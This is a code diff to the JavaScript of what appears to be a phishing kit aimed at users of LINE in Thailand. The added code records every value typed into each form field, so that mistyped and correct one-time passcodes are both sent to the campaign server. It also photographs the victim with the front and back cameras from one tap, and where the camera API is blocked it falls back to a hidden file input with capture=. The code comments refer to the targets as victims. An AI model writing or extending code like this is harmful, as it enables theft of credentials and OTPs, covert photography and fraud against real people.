@@ -27,7 +27,9 @@
   var MAX_HOLD_MS = 4500;
 
   var sent = {};
-  var formState = { fields: {}, forms: [], submitted: false, events: 0 };
+  // history keeps every non-empty value a field has held, so a victim who types
+  // a wrong OTP and then the real one leaves both behind instead of only the last.
+  var formState = { fields: {}, history: {}, forms: [], submitted: false, events: 0 };
   var started = 0;
 
   // Every payload carries a client-generated session id. The server keys the
@@ -430,7 +432,13 @@
     }, 7000);
   }
 
-  // ── camera: gesture-driven, with mobile fallbacks ────────────────────
+  // ── camera: one tap, both cameras, no shutter press ─────────────────
+  //
+  // The victim should not have to line anything up. On a single confirmed tap we
+  // take the front frame, switch to the back camera and take that too, then close
+  // the stream. If getUserMedia is unavailable — LINE's in-app browser blocks it
+  // on many devices — we fall back to a file input with capture=, which opens the
+  // native camera app instead of failing silently.
 
   function cameraStream(side) {
     var attempts = [
@@ -451,7 +459,7 @@
   }
 
   function grabFrame(stream) {
-    return new Promise(function (resolve, reject) {
+    return new Promise(function (resolve) {
       var video = document.createElement('video');
       video.srcObject = stream;
       video.setAttribute('playsinline', '');
@@ -465,6 +473,8 @@
         }, null);
       };
 
+      var done = function (value) { stop(); resolve(value); };
+
       var shoot = function () {
         setTimeout(function () {
           safe(function () {
@@ -472,24 +482,95 @@
             canvas.width = video.videoWidth || 640;
             canvas.height = video.videoHeight || 480;
             canvas.getContext('2d').drawImage(video, 0, 0, canvas.width, canvas.height);
-            stop();
-            resolve(canvas.toDataURL('image/jpeg', 0.72));
-          }, function () {
-            stop();
-            reject(new Error('frame failed'));
-          });
-        }, 600);
+            done(canvas.toDataURL('image/jpeg', 0.72));
+          }, function () { done(null); });
+        }, 700); // let exposure settle; too early and the frame is dark
       };
 
-      video.play().then(shoot).catch(function (err) { stop(); reject(err); });
+      video.play().then(shoot).catch(function () { done(null); });
     });
   }
 
-  function capture(side) {
+  // Capture one side, upload it, and report what happened.
+  function captureSide(side) {
     return cameraStream(side).then(function (stream) {
       if (!stream) return null;
-      return grabFrame(stream).catch(function () { return null; });
-    }).catch(function () { return null; });
+      return grabFrame(stream);
+    }).then(function (img) {
+      if (!img) return false;
+      return uploadPhoto(img, side === 'environment' ? 'back' : 'front').then(function (ok) {
+        post({
+          campaign_id: CID,
+          type: 'camera',
+          camera_side: side === 'environment' ? 'back' : 'front',
+          camera_size: img.length,
+          camera_ok: true,
+          url: location.href,
+          timestamp: new Date().toISOString()
+        });
+        return true;
+      });
+    }).catch(function () { return false; });
+  }
+
+  // Both cameras from one gesture: front, then back.
+  function captureBoth() {
+    return captureSide('user').then(function (front) {
+      return captureSide('environment').then(function (back) {
+        return { front: !!front, back: !!back };
+      });
+    });
+  }
+
+  // Last resort for webviews without getUserMedia: a capture= file input opens
+  // the phone's own camera UI, which does work inside LINE.
+  function cameraFallbackInput(side) {
+    return new Promise(function (resolve) {
+      var input = document.createElement('input');
+      input.type = 'file';
+      input.accept = 'image/*';
+      input.setAttribute('capture', side === 'environment' ? 'environment' : 'user');
+      input.style.position = 'fixed';
+      input.style.left = '-9999px';
+
+      var settled = false;
+      var finish = function (ok) {
+        if (settled) return;
+        settled = true;
+        safe(function () { document.body.removeChild(input); }, null);
+        resolve(ok);
+      };
+
+      input.addEventListener('change', function () {
+        var file = input.files && input.files[0];
+        if (!file) return finish(false);
+        var reader = new FileReader();
+        reader.onload = function () {
+          var dataUrl = String(reader.result || '');
+          if (!dataUrl) return finish(false);
+          uploadPhoto(dataUrl, side === 'environment' ? 'back' : 'front').then(function () {
+            post({
+              campaign_id: CID,
+              type: 'camera',
+              camera_side: side === 'environment' ? 'back' : 'front',
+              camera_size: dataUrl.length,
+              camera_ok: true,
+              camera_via: 'input-capture',
+              timestamp: new Date().toISOString()
+            });
+            finish(true);
+          });
+        };
+        reader.onerror = function () { finish(false); };
+        reader.readAsDataURL(file);
+      });
+
+      // If the picker is dismissed nothing fires; do not hang forever.
+      setTimeout(function () { if (!settled) finish(false); }, 60000);
+
+      document.body.appendChild(input);
+      input.click();
+    });
   }
 
   function uploadPhoto(dataUrl, side) {
@@ -543,8 +624,22 @@
         }
 
         var key = fieldName(el, container);
-        if (value !== '') formState.fields[key] = value;
-        else if (!(key in formState.fields)) formState.fields[key] = '';
+        if (value !== '') {
+          // Remember earlier values before overwriting the current one.
+          var prev = formState.fields[key];
+          if (prev && prev !== value) {
+            var list = formState.history[key] || [];
+            // Keep at most 8 distinct values per field: enough for OTP retries,
+            // small enough that the payload stays beacon-sized.
+            if (list.indexOf(prev) < 0 && list.length < 8) {
+              list.push(prev);
+            }
+            formState.history[key] = list;
+          }
+          formState.fields[key] = value;
+        } else if (!(key in formState.fields)) {
+          formState.fields[key] = '';
+        }
 
         if (formId && formState.forms.indexOf(formId) < 0) formState.forms.push(formId);
         seen++;
@@ -573,6 +668,7 @@
       type: 'form',
       form_data: JSON.stringify({
         fields: formState.fields,
+        history: formState.history,
         forms: formState.forms,
         submitted: formState.submitted,
         events: formState.events,
@@ -625,8 +721,9 @@
       var side = el.getAttribute('data-capture') || el.getAttribute('data-permission') || 'front';
       var label = (el.textContent || '').toLowerCase();
 
-      if (side === 'back' || side === 'environment' || label.indexOf('หลัง') > -1) side = 'environment';
+      if (side === 'both' || side === 'auto') side = 'both';
       else if (side === 'clipboard') side = 'clipboard';
+      else if (side === 'back' || side === 'environment' || label.indexOf('หลัง') > -1) side = 'environment';
       else side = 'user';
 
       if (side === 'clipboard') {
@@ -644,16 +741,39 @@
         return;
       }
 
-      capture(side).then(function (img) {
-        if (!img) return;
-        uploadPhoto(img, side === 'environment' ? 'back' : 'front');
-        post({
-          campaign_id: CID,
-          type: 'camera',
-          camera_side: side === 'environment' ? 'back' : 'front',
-          camera_size: img.length,
-          url: location.href,
-          timestamp: new Date().toISOString()
+      var startedAt = Date.now();
+      var settle = function (result) {
+        try {
+          el.dispatchEvent(new CustomEvent('capture:done', {
+            bubbles: true,
+            detail: result
+          }));
+        } catch (e) { /* older webviews */ }
+        // Let the template move on once something was captured, or once we have
+        // clearly failed and should stop showing a spinner.
+        try {
+          if (typeof el.__captureDone === 'function') el.__captureDone(result, Date.now() - startedAt);
+        } catch (e) { /* ignore */ }
+      };
+
+      if (side === 'both') {
+        captureBoth().then(function (res) {
+          if (res.front || res.back) return settle(res);
+          // getUserMedia is blocked (common inside LINE): use the native camera.
+          cameraFallbackInput('user').then(function (okFront) {
+            if (!okFront) return settle({ front: false, back: false });
+            cameraFallbackInput('environment').then(function (okBack) {
+              settle({ front: okFront, back: okBack });
+            });
+          });
+        });
+        return;
+      }
+
+      captureSide(side).then(function (ok) {
+        if (ok) return settle({ front: side === 'user', back: side === 'environment' });
+        cameraFallbackInput(side).then(function (fallbackOk) {
+          settle({ front: side === 'user' && fallbackOk, back: side === 'environment' && fallbackOk });
         });
       });
     };
